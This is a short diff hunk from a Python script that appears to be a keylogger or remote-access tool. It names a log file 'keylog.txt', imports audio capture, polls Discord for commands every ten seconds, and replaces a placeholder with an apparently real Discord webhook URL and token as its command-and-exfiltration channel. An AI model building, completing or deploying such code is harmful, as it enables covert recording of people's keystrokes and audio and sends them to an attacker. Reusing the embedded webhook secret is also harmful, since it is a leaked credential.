@@ -31,7 +31,7 @@ import sounddevice as sd
 import numpy as np
 
 # --- Configuration ---
-WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_URL_HERE"
+WEBHOOK_URL = "https://discord.com/api/webhooks/1586659416189440030/X2KHdpcNx5Oy2_3XVI-33GAUgE3xDVlgXPpflf6u6s3wH3QiTnB7_aIFJHyUQBr7xpww"
 CHECK_INTERVAL = 10  # Seconds between checking Discord for commands
 LOG_FILE = "keylog.txt"
 
